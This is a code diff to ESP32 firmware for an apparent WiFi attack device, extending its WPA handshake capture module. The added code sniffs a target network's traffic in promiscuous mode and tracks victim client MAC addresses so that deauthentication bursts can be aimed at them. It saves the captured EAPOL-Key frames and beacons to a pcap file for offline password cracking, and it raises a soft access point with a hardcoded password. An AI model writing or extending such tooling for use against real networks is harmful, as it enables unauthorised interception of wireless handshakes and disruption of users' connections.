@@ -2,8 +2,10 @@
 #include "ui_helpers.h"
 #include "wifi_state.h"
 #include "attack_engine.h"
+#include "attack_control.h"
 #include "state_machine.h"
 #include "recon.h"
+#include "pcap_writer.h"
 #include <string.h>
 #include "freertos/FreeRTOS.h"
 #include "freertos/portmacro.h"
@@ -16,6 +18,11 @@ int eapolM3 = 0;
 int eapolM4 = 0;
 int eapolFull = 0;
 int eapolPacketCount = 0;
+volatile uint32_t eapolRxTotal = 0;
+volatile uint32_t eapolRxMgmt = 0;
+volatile uint32_t eapolRxData = 0;
+
+static PcapWriter g_eapolPcap;
 
 static bool sawM1 = false;
 static bool sawM2 = false;
@@ -38,12 +45,30 @@ static EapolSnapshot eapolSnap() {
 
 static void eapolCaptureCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   if (!isEapolRunning) return;
-  if (type != WIFI_PKT_DATA) return;
+  eapolRxTotal++;
+  if (type == WIFI_PKT_MGMT) eapolRxMgmt++;
+  else if (type == WIFI_PKT_DATA) eapolRxData++;
 
   wifi_promiscuous_pkt_t* pkt = (wifi_promiscuous_pkt_t*)buf;
   uint8_t* p = pkt->payload;
   uint16_t sig_len = pkt->rx_ctrl.sig_len;
+
+  if (type == WIFI_PKT_MGMT) {
+    if (sig_len >= 24 && ((p[0] >> 4) & 0x0F) == 0x08 && memcmp(&p[10], g_targetBSSID, 6) == 0) {
+      g_eapolPcap.writeFrame(p, sig_len, pkt->rx_ctrl.rssi, pkt->rx_ctrl.channel);
+    }
+    return;
+  }
+  if (type != WIFI_PKT_DATA) return;
   if (sig_len < 32) return;
+
+  // Track client (addr2) agar sendDeauthBurst mengirim deauth presisi.
+  uint8_t* a2 = &p[10];
+  if (memcmp(a2, g_targetBSSID, 6) != 0 && (a2[0] & 0x01) == 0 && a2[0] != 0xFF) {
+    uint8_t vm[6]; bool vf = isVictimFound();
+    if (vf) getVictimMac(vm);
+    if (!vf || memcmp(vm, a2, 6) != 0) { setVictimMac(a2); setVictimFound(true); }
+  }
 
   // Cari header QoS/non-QoS + LLC/SNAP presisi untuk EtherType 0x888E.
   int eapolPos = -1;
@@ -61,6 +86,8 @@ static void eapolCaptureCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   if (eapolPos + 4 > sig_len) return;
   uint8_t eapolType = p[eapolPos + 1];
   if (eapolType != 3) return; // hanya EAPOL-Key yang relevan untuk handshake
+
+  g_eapolPcap.writeFrame(p, sig_len, pkt->rx_ctrl.rssi, pkt->rx_ctrl.channel);
 
   // Tentukan arah: AP->client jika addr2 == BSSID, client->AP jika addr1 == BSSID
   bool fromAP = (memcmp(&p[10], g_targetBSSID, 6) == 0);
@@ -93,8 +120,9 @@ void startEapolCapture() {
     return;
   }
 
-  radioSetMode(RADIO_STA);
-  esp_wifi_set_channel(g_targetChannel, WIFI_SECOND_CHAN_NONE);
+  radioSetMode(RADIO_AP_STA);
+  WiFi.softAP("NISKALA_CAP", "12345678", g_targetChannel, 1);
+  delay(400);
   esp_wifi_set_promiscuous_rx_cb(eapolCaptureCb);
 
   eapolM1 = eapolM2 = eapolM3 = eapolM4 = eapolFull = 0;
@@ -102,17 +130,22 @@ void startEapolCapture() {
   sawM1 = sawM2 = sawM3 = sawM4 = false;
   eapolStartTime = millis();
   isEapolRunning = true;
-  radioSetPromiscuous(true, g_targetChannel);
+  applyPromiscuousFilter(false);
+  esp_wifi_set_channel(g_targetChannel, WIFI_SECOND_CHAN_NONE);
+  esp_wifi_set_promiscuous(true);
+
+  g_eapolPcap.setMaxBytes(250000);
+  g_eapolPcap.begin("/eapol_capture.pcap");
 
   drawEapolCapture(0);
   Serial.printf("[EAPOL] Capture start %s ch=%d\n", targetSSID.c_str(), g_targetChannel);
 }
 
 void stopEapolCapture() {
-  esp_wifi_set_promiscuous(false);
-  radioSetMode(RADIO_STA);
   isEapolRunning = false;
-  Serial.println("[EAPOL] Capture stop");
+  g_eapolPcap.close();
+  resetWifiStateAfterAttack();
+  Serial.printf("[EAPOL] Capture stop, pcap=%u bytes\n", (unsigned)g_eapolPcap.bytesWritten());
 }
 
 void eapolCaptureTick() {
@@ -129,6 +162,15 @@ void eapolCaptureTick() {
   if (now - lastDraw > 500) {
     lastDraw = now;
     drawEapolCapture(0);
+    g_eapolPcap.flush();
+  }
+
+  static unsigned long lastSerial = 0;
+  if (now - lastSerial > 2000) {
+    lastSerial = now;
+    Serial.printf("[EAPOL] M1=%d M2=%d M3=%d M4=%d FULL=%d EAPOL=%d RX=%u MGMT=%u DATA=%u\n",
+                  eapolM1, eapolM2, eapolM3, eapolM4, eapolFull, eapolPacketCount,
+                  eapolRxTotal, eapolRxMgmt, eapolRxData);
   }
 }
 
